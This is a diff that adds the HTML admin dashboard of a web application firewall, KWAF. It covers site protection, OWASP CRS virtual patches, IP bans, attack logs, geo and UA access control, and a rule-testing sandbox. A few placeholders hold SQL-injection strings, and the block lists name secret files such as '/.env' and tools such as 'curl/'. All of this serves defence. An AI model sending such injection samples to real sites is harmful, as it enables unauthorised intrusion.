+    <button data-tab="logs" onclick="switchTab('logs')"><span class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M14 2.5H6.5A1.5 1.5 0 0 0 5 4v16a1.5 1.5 0 0 0 1.5 1.5h11A1.5 1.5 0 0 0 19 20V7.5L14 2.5Z"/><path d="M14 2.5V7.5h5"/><path d="M8.5 12.5h7"/><path d="M8.5 16.5h4.5"/></svg></span>攻击日志</button>
+    <button data-tab="tools" onclick="switchTab('tools')"><span class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M14.7 6.3a4.5 4.5 0 0 0-6 5.7L3 17.7 6.3 21l5.7-5.7a4.5 4.5 0 0 0 5.7-6L14.5 12l-2.5-2.5 2.7-3.2Z"/></svg></span>安全工具箱</button>
+    <button data-tab="settings" onclick="switchTab('settings')"><span class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12.22 2h-.44a2 2 0 0 0-2 2v.18a2 2 0 0 1-1 1.73l-.43.25a2 2 0 0 1-2 0l-.15-.08a2 2 0 0 0-2.73.73l-.22.38a2 2 0 0 0 .73 2.73l.15.1a2 2 0 0 1 1 1.72v.51a2 2 0 0 1-1 1.74l-.15.09a2 2 0 0 0-.73 2.73l.22.38a2 2 0 0 0 2.73.73l.15-.08a2 2 0 0 1 2 0l.43.25a2 2 0 0 1 1 1.73V20a2 2 0 0 0 2 2h.44a2 2 0 0 0 2-2v-.18a2 2 0 0 1 1-1.73l.43-.25a2 2 0 0 1 2 0l.15.08a2 2 0 0 0 2.73-.73l.22-.39a2 2 0 0 0-.73-2.73l-.15-.08a2 2 0 0 1-1-1.74v-.5a2 2 0 0 1 1-1.74l.15-.09a2 2 0 0 0 .73-2.73l-.22-.38a2 2 0 0 0-2.73-.73l-.15.08a2 2 0 0 1-2 0l-.43-.25a2 2 0 0 1-1-1.73V4a2 2 0 0 0-2-2z"/><circle cx="12" cy="12" r="3"/></svg></span>全局设置</button>
+    <span class="nav-sep"></span>
+    <button type="button" class="nav-screen" onclick="openBigScreen()"><span class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="9"/><path d="M3 12h18"/><ellipse cx="12" cy="12" rx="4" ry="9"/></svg></span>防护大屏</button>
+  </div>
+
+  <div class="main">
+    <div class="tab-pane active" id="pane-overview">
+      <div id="ovWarnings"></div>
+      <div class="grid-stats">
+        <div class="stat-card">
+          <div class="stat-head"><span class="stat-title">累计处理请求</span><span class="stat-hicon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M22 12h-4l-3 9L9 3l-3 9H2"/></svg></span></div>
+          <div class="stat-main"><span class="num" id="stTotal">0</span><span class="stat-unit">次请求</span></div>
+          <div class="stat-foot">正常放行 <b id="stAllowed">0</b> 次</div>
+        </div>
+        <div class="stat-card danger">
+          <div class="stat-head"><span class="stat-title">已拦截攻击</span><span class="stat-hicon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M12 2.6 4.2 5.6v5.9c0 4.9 3.3 9 7.8 10.6 4.5-1.6 7.8-5.7 7.8-10.6V5.6L12 2.6Z"/><path d="M12 8v4"/><path d="M12 15.5h.01"/></svg></span></div>
+          <div class="stat-main"><span class="num" id="stBlocked">0</span><span class="stat-unit">次拦截</span></div>
+          <div class="stat-ratio">
+            <div class="ratio-line"><span>拦截占比（占总请求）</span><b id="stBlockPct">0%</b></div>
+            <div class="ratio-bar"><i id="stBlockBar"></i></div>
+          </div>
+          <div class="stat-foot">爆破封禁 <b id="stBrute">0</b> 次</div>
+        </div>
+        <div class="stat-card warn">
+          <div class="stat-head"><span class="stat-title">CC 限流 (429)</span><span class="stat-hicon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg></span></div>
+          <div class="stat-main"><span class="num" id="stRate">0</span><span class="stat-unit">次频率超限请求</span></div>
+          <div class="stat-foot">观察模式命中 <b id="stObs">0</b> 次</div>
+        </div>
+        <div class="stat-card">
+          <div class="stat-head"><span class="stat-title">当前封禁中 IP</span><span class="stat-hicon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="9"/><path d="m5.6 5.6 12.8 12.8"/></svg></span></div>
+          <div class="stat-main"><span class="num" id="stBans">0</span><span class="stat-unit">个封禁地址</span></div>
+          <div class="stat-foot">受保护站点 <b id="stSites">0</b> 个</div>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-h">
+          <div><h3>24 小时安全态势</h3><div class="sub" id="ovEngineInfo">引擎信息加载中...</div></div>
+          <div class="actions">
+            <label class="switch-line" style="font-size:12px;font-weight:500"><input type="checkbox" id="autoRefreshOv" checked onchange="toggleOvTimer()">5 秒自动刷新</label>
+            <button class="btn btn-sm" onclick="reconcilePorts()">同步新站点端口</button>
+          </div>
+        </div>
+        <div class="bar-chart" id="hourlyChart"></div>
+        <div class="chart-labels" id="hourlyLabels"></div>
+      </div>
+
+      <div class="overview-2col">
+        <div class="card" style="margin-bottom:0">
+          <div class="card-h"><h3>最新安全事件</h3><button class="btn btn-sm" onclick="switchTab('logs')">查看全部日志<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></button></div>
+          <div class="table-wrap">
+            <table class="compact-table">
+              <colgroup><col style="width:64px"><col style="width:114px"><col style="width:80px"><col><col style="width:34%"></colgroup>
+              <thead><tr><th>时间</th><th>IP</th><th>动作</th><th>命中说明</th><th>URI</th></tr></thead>
+              <tbody id="recentEventsBody"><tr><td colspan="5" class="empty">加载中...</td></tr></tbody>
+            </table>
+          </div>
+        </div>
+        <div class="card" style="margin-bottom:0">
+          <div class="card-h"><h3>攻击来源 IP Top 10</h3><button class="btn btn-sm" onclick="openBigScreen()">3D 大屏</button></div>
+          <ul class="rank-list" id="topIPs"><li class="rank-empty">暂无数据</li></ul>
+        </div>
+      </div>
+
+      <div class="grid-3eq">
+        <div class="card" style="margin-bottom:0">
+          <div class="card-h"><h3>命中规则 Top 10</h3><span class="small">按攻击类型归类</span></div>
+          <ul class="rank-list" id="topRules"><li class="rank-empty">暂无数据</li></ul>
+        </div>
+        <div class="card" style="margin-bottom:0">
+          <div class="card-h"><h3>攻击来源国家 / 地区 Top 10</h3><span class="small">离线 GeoIP 归属地库</span></div>
+          <ul class="rank-list" id="topRegions"><li class="rank-empty">暂无地区数据</li></ul>
+        </div>
+        <div class="card" style="margin-bottom:0">
+          <div class="card-h"><h3>被攻击目标 Top 10</h3><span class="small">按域名 + 路径统计</span></div>
+          <ul class="rank-list" id="topTargets"><li class="rank-empty">暂无目标统计</li></ul>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-h"><h3>运行状态与端口拓扑</h3></div>
+        <div id="runtimeInfo" class="small mono">加载中...</div>
+      </div>
+    </div>
+
+    <div class="tab-pane" id="pane-sites">
+      <div class="page-head">
+        <div><h2>站点防护</h2><p>管理宝塔站点的 KWAF 接入与防护模式，开启防护自动备份原配置并接管 80/443</p></div>
+        <div class="page-actions">
+          <button class="btn" onclick="reconcilePorts()">同步新站点端口</button>
+          <button class="btn" onclick="loadSites()"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M21 12a9 9 0 1 1-2.64-6.36"/><path d="M21 3v6h-6"/></svg>刷新列表</button>
+        </div>
+      </div>
+      <div id="sitesWarnings"></div>
+      <div class="alert alert-info" style="margin-bottom:14px;line-height:1.6">新站点默认以<strong>拦截模式</strong>接入，命中攻击返回 403 并支持自动封禁；接入后可在列表中随时一键切换「观察」或「关闭防护」。配置写入前自动备份，<code>nginx -t</code> 校验失败会自动回滚。</div>
+      <div class="card">
+        <div class="card-h">
+          <div><h3>宝塔站点防护列表</h3><div class="sub" id="sitesSummary">正在读取...</div></div>
+        </div>
+        <div class="table-wrap scroll-table" style="max-height:600px">
+          <table>
+            <thead><tr><th>站点名称</th><th>绑定域名</th><th>运行状态</th><th>KWAF 防护模式</th><th style="min-width:230px">操作</th></tr></thead>
+            <tbody id="sitesBody"><tr><td colspan="5" class="empty">加载中...</td></tr></tbody>
+          </table>
+        </div>
+      </div>
+    </div>
+
+    <div class="tab-pane" id="pane-rules">
+      <div class="page-head">
+        <div><h2>规则与补丁</h2><p>Coraza + OWASP CRS 规则引擎状态，以及针对特定漏洞的自定义虚拟补丁</p></div>
+        <div class="page-actions">
+          <button class="btn btn-primary" onclick="openPatchModal()"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" aria-hidden="true"><path d="M12 5v14"/><path d="M5 12h14"/></svg>新增虚拟补丁</button>
+        </div>
+      </div>
+      <div class="card">
+        <div class="card-h"><h3>规则引擎运行状态</h3><span class="small">支持 SQLi / XSS / RCE / LFI / 文件上传 / 反序列化 / CMS 漏洞规则族</span></div>
+        <div id="crsInfoLine" class="alert alert-ok small">加载中...</div>
+      </div>
+      <div class="card">
+        <div class="card-h">
+          <div><h3>虚拟补丁规则列表</h3><div class="sub">用 SecLang 编写精准拦截规则，保存前自动全量试编译，语法错误不会生效</div></div>
+        </div>
+        <div class="tpl-bar">
+          <span class="lbl">快速创建模板：</span>
+          <div class="actions">
+            <button class="btn btn-sm" onclick="fillExample('jndi')">Log4j JNDI 注入</button>
+            <button class="btn btn-sm" onclick="fillExample('thinkphp')">ThinkPHP 路由 RCE</button>
+            <button class="btn btn-sm" onclick="fillExample('backup')">敏感备份文件下载</button>
+          </div>
+          <span class="small" style="margin-left:auto">点击模板自动打开编辑框，可直接保存</span>
+        </div>
+        <div class="table-wrap scroll-table">
+          <table>
+            <thead><tr><th>名称 / CVE</th><th>适用目标</th><th>级别</th><th>动作</th><th>状态</th><th style="width:220px">操作</th></tr></thead>
+            <tbody id="vpBody"><tr><td colspan="6" class="empty">加载中...</td></tr></tbody>
+          </table>
+        </div>
+      </div>
+    </div>
+
+    <div class="tab-pane" id="pane-bans">
+      <div class="page-head">
+        <div><h2>封禁与白名单</h2><p>查看和管理临时/永久封禁 IP，配置豁免检测的白名单与永久拦截的黑名单网段</p></div>
+      </div>
+      <div class="subnav">
+        <button class="active" onclick="switchSub(this,'banListPane')">IP 封禁名单</button>
+        <button onclick="switchSub(this,'banAclPane')">IP 黑白名单网段</button>
+      </div>
+
+      <div class="subpane active" id="banListPane">
+        <div class="card">
+          <div class="card-h">
+            <div><h3>封禁 IP 列表</h3><div class="sub">包含手动封禁与智能自动封禁；白名单 IP 优先豁免</div></div>
+            <button class="btn btn-sm" onclick="loadBans()">刷新</button>
+          </div>
+          <div class="add-ban-bar">
+            <span class="small" style="font-weight:600;color:var(--text)">手动封禁</span>
+            <input type="text" id="banIpInput" placeholder="输入 IP，如 1.2.3.4" style="width:210px" onkeydown="if(event.key==='Enter')addBan()">
+            <select id="banSecSelect">
+              <option value="600">封禁 10 分钟</option>
+              <option value="1800" selected>封禁 30 分钟</option>
+              <option value="3600">封禁 1 小时</option>
+              <option value="86400">封禁 24 小时</option>
+              <option value="-1">永久封禁</option>
+            </select>
+            <button class="btn btn-danger" onclick="addBan()">添加封禁</button>
+          </div>
+          <div class="toolbar clean">
+            <input type="text" id="banFilterKw" class="filter-input" placeholder="搜索 IP / 归属地 / 原因" oninput="renderBansTable()" style="width:230px">
+            <select id="banFilterType" onchange="renderBansTable()">
+              <option value="">全部封禁类型</option><option value="manual">仅手动封禁</option><option value="autoban">智能自动封禁</option><option value="cc">CC 自动封禁</option><option value="brute">爆破自动封禁</option>
+            </select>
+            <span class="small" id="bansSummaryLine" style="margin-left:auto"></span>
+            <button class="btn btn-sm" onclick="clearBansByMode('auto')">清理自动临时封禁</button>
+            <button class="btn btn-sm" onclick="exportBansTxt()">导出 TXT</button>
+          </div>
+          <div class="table-wrap scroll-table">
+            <table>
+              <thead><tr><th>IP 地址</th><th>归属地</th><th>类型</th><th>原因</th><th>剩余时间</th><th>拦截次数</th><th>操作</th></tr></thead>
+              <tbody id="bansBody"><tr><td colspan="7" class="empty">加载中...</td></tr></tbody>
+            </table>
+          </div>
+        </div>
+      </div>
+
+      <div class="subpane" id="banAclPane">
+        <div class="grid-2 flush">
+          <div class="card">
+            <div class="card-h"><h3>IP / CIDR 白名单</h3><span class="badge b-green">豁免一切检测</span></div>
+            <p class="small" style="margin-top:0">白名单内的 IP 将<strong>跳过</strong> WAF 规则检测、CC 限流和封禁拦截，适合放行办公出口 IP 或监控探针。</p>
+            <textarea id="whitelistInput" rows="8" class="mono" style="width:100%" placeholder="每行一个 IP 或网段，例如：&#10;127.0.0.1/32&#10;1.2.3.4"></textarea>
+            <div class="small mt8">建议保留 <code>127.0.0.1/32</code> 与 <code>::1/128</code> 以保证本机健康检查。</div>
+            <button class="btn btn-primary mt12" onclick="saveWhitelist()">保存白名单并热生效</button>
+          </div>
+          <div class="card">
+            <div class="card-h"><h3>IP / CIDR 黑名单网段</h3><span class="badge b-red">按站点模式拦截</span></div>
+            <p class="small" style="margin-top:0">支持单个 IP 或 CIDR 网段（如 <code>45.137.0.0/24</code>），命中后按站点模式拦截或记录，<strong>白名单优先豁免</strong>。</p>
+            <textarea id="blockCidrsInput" rows="8" class="mono" style="width:100%" placeholder="每行一个 IP 或网段，例如：&#10;45.137.0.0/24&#10;203.0.113.66"></textarea>
+            <div class="small mt8">支持网段批量封禁，适合封禁整段恶意机房来源。</div>
+            <button class="btn btn-danger-o mt12" onclick="saveBlockCidrs()">保存黑名单网段</button>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div class="tab-pane" id="pane-logs">
+      <div class="page-head">
+        <div><h2>攻击日志</h2><p>仅记录拦截、限流、封禁与观察命中事件，敏感参数自动打码，不记录明文密码</p></div>
+        <div class="page-actions">
+          <label class="ck-inline"><input type="checkbox" id="autoRefreshLogs" onchange="toggleLogTimer()" style="width:auto;margin:0"> 5 秒自动刷新</label>
+          <button class="btn" onclick="loadEvents()">刷新</button>
+          <button class="btn" onclick="exportLogsCsv()">导出 CSV</button>
+        </div>
+      </div>
+      <div class="card">
+        <div class="card-h"><h3>日志查询</h3><span class="small">支持多条件组合筛选，导出 CSV 时沿用当前筛选条件</span></div>
+        <div class="filter-bar">
+          <div class="f-item"><label>处置动作</label><select id="logAction"><option value="">全部动作</option><option value="403">拦截 (403)</option><option value="429">限流 (429)</option><option value="ban">封禁 (ban)</option><option value="observe">观察命中</option><option value="log">仅记录</option></select></div>
+          <div class="f-item"><label>攻击分类</label><select id="logCat"><option value="">全部类型</option><option value="web">Web 攻击</option><option value="acl">访问控制 ACL</option><option value="cc">CC 限流</option><option value="brute">登录爆破</option><option value="scanner">恶意扫描</option><option value="geo">地域拦截</option><option value="autoban">自动封禁</option><option value="ban">封禁拦截</option></select></div>
+          <div class="f-item"><label>来源 IP</label><input type="text" id="logIp" placeholder="如 1.2.3.4" onkeydown="if(event.key==='Enter')loadEvents()"></div>
+          <div class="f-item"><label>关键词（URI / 域名 / 说明 / UA）</label><input type="text" id="logKw" placeholder="输入关键字回车或点击查询" onkeydown="if(event.key==='Enter')loadEvents()"></div>
+          <div class="f-item"><label>显示条数</label><select id="logLimit"><option value="100">100 条</option><option value="300" selected>300 条</option><option value="1000">1000 条</option></select></div>
+          <button class="btn btn-primary" style="height:34px" onclick="loadEvents()">查询</button>
+        </div>
+        <div class="table-wrap scroll-table" style="max-height:560px">
+          <table>
+            <thead><tr><th>时间</th><th>来源 IP</th><th>归属地</th><th>域名</th><th>URI</th><th>分类</th><th>动作</th><th>规则 ID</th><th>命中说明</th><th>操作</th></tr></thead>
+            <tbody id="logsBody"><tr><td colspan="10" class="empty">加载中...</td></tr></tbody>
+          </table>
+        </div>
+      </div>
+    </div>
+
+    <div class="tab-pane" id="pane-acl">
+      <div class="page-head">
+        <div><h2>访问控制</h2><p>基于来源国家/地区、URL 路径、User-Agent 与 HTTP 方法的精细化准入控制</p></div>
+      </div>
+      <div class="subnav">
+        <button class="active" onclick="switchSub(this,'aclGeoPane')">地域访问控制</button>
+        <button onclick="switchSub(this,'aclRulesPane')">URL / UA / 方法规则</button>
+      </div>
+
+      <div class="subpane active" id="aclGeoPane">
+        <div class="card">
+          <div class="card-h">
+            <div><h3>国家 / 地区拦截名单</h3><div class="sub">点击国家标签勾选或取消，保存后热生效；也可在大屏悬停国家后直接发起地域拦截</div></div>
+            <button class="btn btn-primary" onclick="saveAclGeo()">保存地域拦截策略</button>
+          </div>
+          <div class="toolbar clean" style="gap:22px">
+            <label class="switch-line"><input type="checkbox" id="aclChinaOnly"> 仅放行中国大陆 IP（其他国家来源按站点模式处理）</label>
+            <label class="switch-line"><input type="checkbox" id="aclBlockEmptyUA"> 拦截空 User-Agent 请求</label>
+          </div>
+          <div class="sub-title">当前已拦截国家 / 地区（点击 × 移除）</div>
+          <div id="aclBlockedTags" style="min-height:34px;padding:2px 0"><span class="small">未指定单独拦截国家</span></div>
+          <div class="toolbar clean mt8">
+            <input type="text" id="aclCountryKw" class="filter-input" placeholder="搜索国家中文名或两位代码（如 美国 / US）" oninput="renderAclCountryGrid()" style="width:300px">
+            <button class="btn btn-sm" onclick="addCommonRiskCountries()">勾选常见高风险国家</button>
+            <button class="btn btn-sm" onclick="aclSelectedCC.clear();renderAclSelectedTags();renderAclCountryGrid();">清空勾选</button>
+            <span class="small" id="aclCountryCountHint" style="margin-left:auto"></span>
+          </div>
+          <div class="acl-chips" id="aclCountryGrid"><div class="small" style="padding:10px">正在加载全球国家列表...</div></div>
+          <div class="small mt12">规则遵循站点模式：拦截模式返回阻断页，观察模式仅记录日志；白名单 IP 始终豁免。修改后需点击右上角「保存地域策略」。</div>
+        </div>
+      </div>
+
+      <div class="subpane" id="aclRulesPane">
+        <div class="card">
+          <div class="card-h">
+            <div><h3>URL 黑白名单与自定义 UA 拦截</h3><div class="sub">大小写不敏感匹配；URL 黑名单匹配完整 RequestURI，URL 白名单按路径前缀安全匹配</div></div>
+          </div>
+          <div class="form-row" style="grid-template-columns:repeat(3,minmax(0,1fr))">
+            <div class="form-item">
+              <label>URL 黑名单（每行一个关键字）</label>
+              <textarea id="aclBlockURIs" rows="8" class="mono" placeholder="例如：&#10;/.env&#10;/.git/&#10;wp-config.php.bak"></textarea>
+              <div class="form-help">适合封禁敏感备份文件、特定漏洞路径</div>
+            </div>
+            <div class="form-item">
+              <label>URL 白名单（每行一个路径前缀）</label>
+              <textarea id="aclAllowURIs" rows="8" class="mono" placeholder="例如：&#10;/api/pay/callback&#10;/webhook/github"></textarea>
+              <div class="form-help">解决支付/第三方回调误拦；支持末尾 * 通配，仍受 CC 与封禁约束</div>
+            </div>
+            <div class="form-item">
+              <label>自定义 UA 黑名单（每行一个子串）</label>
+              <textarea id="aclBlockUAs" rows="8" class="mono" placeholder="例如：&#10;python-requests&#10;curl/&#10;Go-http-client"></textarea>
+              <div class="form-help">叠加在内置扫描器指纹库（sqlmap/nuclei 等）之上</div>
+            </div>
+          </div>
+        </div>
+        <div class="card">
+          <div class="card-h"><h3>HTTP 请求方法管控</h3><span class="small">勾选需要禁用的高风险方法，常规网站一般只需 GET / POST / HEAD</span></div>
+          <div id="aclMethodsBox" class="actions" style="gap:10px"></div>
+          <div class="alert alert-warn small mt12" style="margin-bottom:0">RESTful API、WebDAV 或跨域前端（CORS 预检 OPTIONS）若使用 PUT / DELETE / PATCH / OPTIONS，请勿勾选对应方法。</div>
+        </div>
+        <div class="save-bar">
+          <span class="small">以上 URL / UA 与 HTTP 方法策略统一保存后立即生效</span>
+          <button class="btn btn-primary" onclick="saveAclAll()">保存 URL / UA / 方法策略</button>
+        </div>
+      </div>
+    </div>
+
+    <div class="tab-pane" id="pane-tools">
+      <div class="page-head">
+        <div><h2>安全工具箱</h2><p>使用真实规则引擎进行攻击样本沙盒演练，或导出安全运营报告</p></div>
+      </div>
+      <div class="subnav">
+        <button class="active" onclick="switchSub(this,'toolSimPane')">攻击样本演练</button>
+        <button onclick="switchSub(this,'toolReportPane')">运营报告与导出</button>
+      </div>
+
+      <div class="subpane active" id="toolSimPane">
+        <div class="card">
+          <div class="card-h">
+            <div><h3>规则沙盒演练</h3><div class="sub">使用真实 CRS + 虚拟补丁 + ACL 配置评估结果，<strong>不写入攻击日志、不触发封禁</strong></div></div>
+            <button class="btn btn-primary" onclick="runSimulation()">开始演练</button>
+          </div>
+          <div class="tpl-bar" style="flex-wrap:wrap">
+            <span class="lbl">快速填入样本：</span>
+            <div class="actions">
+              <button class="btn btn-sm" onclick="fillSimSample('sqli')">SQL 注入</button>
+              <button class="btn btn-sm" onclick="fillSimSample('xss')">XSS 跨站</button>
+              <button class="btn btn-sm" onclick="fillSimSample('rce')">命令注入</button>
+              <button class="btn btn-sm" onclick="fillSimSample('lfi')">路径穿越</button>
+              <button class="btn btn-sm" onclick="fillSimSample('jndi')">Log4j JNDI</button>
+              <button class="btn btn-sm" onclick="fillSimSample('postbody')">POST 注入</button>
+              <button class="btn btn-sm" onclick="fillSimSample('scanner')">扫描器 UA</button>
+              <button class="btn btn-sm" onclick="fillSimSample('normal')">正常对照</button>
+            </div>
+          </div>
+          <div class="form-row" style="grid-template-columns:130px 1fr 1.2fr">
+            <div class="form-item"><label>请求方法</label><select id="simMethod"><option value="GET">GET</option><option value="POST">POST</option><option value="PUT">PUT</option><option value="DELETE">DELETE</option><option value="TRACE">TRACE</option></select></div>
+            <div class="form-item"><label>模拟来源 IP（测试黑白名单）</label><input id="simIP" class="mono" placeholder="默认 198.51.100.77"></div>
+            <div class="form-item"><label>请求 Host 域名</label><input id="simHost" class="mono" placeholder="example.com"></div>
+          </div>
+          <div class="form-row" style="grid-template-columns:1.3fr 1fr">
+            <div class="form-item"><label>请求 URI（含查询参数）</label><input id="simUri" class="mono" placeholder="/index.php?id=1%27%20OR%201=1"></div>
+            <div class="form-item"><label>User-Agent</label><input id="simUA" class="mono" value="Mozilla/5.0 (Windows NT 10.0; Win64; x64) KWAF-Test"></div>
+          </div>
+          <div class="form-item"><label>POST 请求体（可选）</label><textarea id="simBody" rows="3" class="mono" placeholder="username=admin&password=1' OR '1'='1"></textarea></div>
+          <div class="sub-title">演练结果</div>
+          <div id="simResult"><div class="small">尚未执行演练，可点击上方样本快速填入后点击「开始演练」。</div></div>
+        </div>
+      </div>
+
+      <div class="subpane" id="toolReportPane">
+        <div class="card">
+          <div class="card-h">
+            <div><h3>安全运营报告与数据导出</h3><div class="sub">报表可用于运维日报、安全汇报或归档留证</div></div>
+            <button class="btn btn-sm" onclick="loadReportSummary()">刷新摘要</button>
+          </div>
+          <div class="actions" style="margin-bottom:14px">
+            <button class="btn btn-primary" onclick="exportLogsCsv()">导出攻击日志 CSV</button>
+            <button class="btn" onclick="exportSecurityReportHtml()">下载 HTML 安全报告</button>
+            <button class="btn" onclick="copySecuritySummary()">复制文本摘要</button>
+            <button class="btn" onclick="exportBansTxt()">导出封禁名单 TXT</button>
+          </div>
+          <pre id="reportPreview" class="mono" style="margin:0;padding:14px;background:var(--th-bg);border:1px solid var(--line);border-radius:8px;white-space:pre-wrap;font-size:12.5px;line-height:1.7;max-height:380px;overflow:auto">正在加载运行摘要...</pre>
+        </div>
+      </div>
+    </div>
+
+    <div class="tab-pane" id="pane-settings">
+      <div class="page-head">
+        <div><h2>全局设置</h2><p>调整全局防护策略、自动封禁阈值与系统维护选项，修改后统一保存热生效</p></div>
+      </div>
+      <div class="subnav">
+        <button class="active" onclick="switchSub(this,'setBasicPane')">防护与 CC 限速</button>
+        <button onclick="switchSub(this,'setAutoBanPane')">自动封禁与地域</button>
+        <button onclick="switchSub(this,'setBrutePane')">登录爆破防护</button>
+        <button onclick="switchSub(this,'setSysPane')">大屏定位与系统维护</button>
+      </div>
+
+      <div class="subpane active" id="setBasicPane">
+        <div class="card">
+          <div class="card-h"><h3>Web 基础防护</h3><span class="small">对所有已接入站点生效</span></div>
+          <div class="grid-4" style="grid-template-columns:1fr 1fr 1.4fr;margin-bottom:0">
+            <div class="form-item"><label>Web 攻击拦截状态码</label><select id="cfgWebBlockStatus"><option value="403">403 Forbidden（推荐）</option><option value="429">429 Too Many Requests</option><option value="406">406 Not Acceptable</option></select></div>
+            <div class="form-item"><label>请求体检测上限（KB）</label><input type="number" id="cfgBodyLimitKB" min="64" max="65536" step="64"></div>
+            <div class="form-item"><label>扫描器防护</label><div class="switch-line"><input type="checkbox" id="cfgScannerBlock"> 拦截常见扫描器 UA（sqlmap/nuclei 等）</div></div>
+          </div>
+          <div class="form-help" style="margin-top:8px">请求体超出上限部分仍会完整转发给网站，仅检测前 N KB，保护大文件上传。</div>
+        </div>
+        <div class="card">
+          <div class="card-h"><h3>CC 频率限制（防刷）</h3><span class="small">按「来源 IP + 站点域名」令牌桶限速</span></div>
+          <div class="grid-4">
+            <div class="form-item"><label>CC 防护开关</label><div class="switch-line"><input type="checkbox" id="cfgCCEnabled"> 启用 CC 频率限制</div></div>
+            <div class="form-item"><label>窗口内最大请求数</label><input type="number" id="cfgCCMax" min="1" max="100000"></div>
+            <div class="form-item"><label>CC 窗口时长（秒）</label><input type="number" id="cfgCCWindow" min="1" max="86400"></div>
+            <div class="form-item"><label>超限后的处置</label><select id="cfgCCAction" onchange="toggleCCBanSec()"><option value="429">返回 429 限流（推荐）</option><option value="ban">直接临时封禁 IP</option></select></div>
+          </div>
+          <div class="grid-4" style="margin-bottom:0">
+            <div class="form-item"><label>CC 封禁时长（秒）</label><input type="number" id="cfgCCBanSec" min="60" max="864000"></div>
+            <div class="form-item"><label>单接口细分限速</label><div class="switch-line"><input type="checkbox" id="cfgCCPerURI"> 开启按 IP+URI 限速</div></div>
+            <div class="form-item"><label>单 IP+路径最大请求数</label><input type="number" id="cfgCCPerURIMax" min="1" max="100000"></div>
+            <div class="form-item"></div>
+          </div>
+        </div>
+      </div>
+
+      <div class="subpane" id="setAutoBanPane">
+        <div class="card">
+          <div class="card-h"><h3>智能自动封禁</h3><span class="small">仅拦截模式下自动执行封禁，白名单 IP 始终豁免</span></div>
+          <div class="grid-4" style="margin-bottom:0">
+            <div class="form-item"><label>功能开关</label><div class="switch-line"><input type="checkbox" id="cfgAutoBanEnabled"> 启用智能自动封禁</div></div>
+            <div class="form-item"><label>触发阈值（拦截次数）</label><input type="number" id="cfgAutoBanThreshold" min="2" max="10000"></div>
+            <div class="form-item"><label>统计窗口（秒）</label><input type="number" id="cfgAutoBanWindow" min="10"></div>
+            <div class="form-item"><label>封禁时长（秒）</label><input type="number" id="cfgAutoBanSec" min="60"></div>
+          </div>
+          <div class="form-help" style="margin-top:8px">单 IP 在统计窗口内被拦截次数达到阈值后自动加入临时封禁名单。</div>
+        </div>
+        <div class="card">
+          <div class="card-h"><h3>地域与 UA 基础限制</h3><span class="small">更详细的国家勾选请在「访问控制 → 地域访问控制」中配置</span></div>
+          <div class="grid-4" style="margin-bottom:0">
+            <div class="form-item"><label>地域准入</label><div class="switch-line"><input type="checkbox" id="cfgChinaOnly"> 仅放行中国大陆 IP</div></div>
+            <div class="form-item"><label>UA 校验</label><div class="switch-line"><input type="checkbox" id="cfgBlockEmptyUA"> 拦截空 User-Agent</div></div>
+            <div class="form-item" style="grid-column:span 2"><label>指定国家/地区拦截代码（ISO 两位代码，逗号分隔）</label><input type="text" id="cfgBlockCountries" placeholder="如 US,IN,BR,RU,NL" class="mono"></div>
+          </div>
+          <div class="form-help" style="margin-top:8px">开启「仅放行中国大陆」前建议先将办公出口 IP 加入白名单，避免自身被误拦。</div>
+        </div>
+      </div>
+
+      <div class="subpane" id="setBrutePane">
+        <div class="card">
+          <div class="card-h"><h3>登录爆破防护</h3><span class="small">仅检查下列登录路径的 POST 请求，支持状态码与关键字双判定</span></div>
+          <div class="grid-4">
+            <div class="form-item"><label>功能开关</label><div class="switch-line"><input type="checkbox" id="cfgBruteEnabled"> 启用登录爆破检测</div></div>
+            <div class="form-item"><label>窗口内最大失败次数</label><input type="number" id="cfgBruteMax" min="1" max="1000"></div>
+            <div class="form-item"><label>统计窗口（秒）</label><input type="number" id="cfgBruteWindow" min="10"></div>
+            <div class="form-item"><label>封禁时长（秒）</label><input type="number" id="cfgBruteBanSec" min="60"></div>
+          </div>
+          <div class="form-row" style="grid-template-columns:1fr 1fr">
+            <div class="form-item"><label>登录接口路径（每行一个）</label><textarea id="cfgBrutePaths" rows="5" class="mono"></textarea></div>
+            <div class="form-item"><label>失败判定关键字（每行一个，兼容返回 200 的 CMS）</label><textarea id="cfgBruteKeywords" rows="5" class="mono"></textarea></div>
+          </div>
+          <div class="form-item" style="max-width:320px;margin-top:14px"><label>判定失败的后端状态码（逗号分隔）</label><input type="text" id="cfgBruteCodes" placeholder="401" class="mono"></div>
+        </div>
+      </div>
+
+      <div class="subpane" id="setSysPane">
+        <div class="card">
+          <div class="card-h"><h3>大屏服务器位置标注</h3><span class="small">仅用于防护大屏上的服务器定位标签与攻击弧线起点</span></div>
+          <div class="form-row" style="margin-bottom:0">
+            <div class="form-item"><label>所在地名称</label><input type="text" id="cfgServerLabel" placeholder="中国香港"></div>
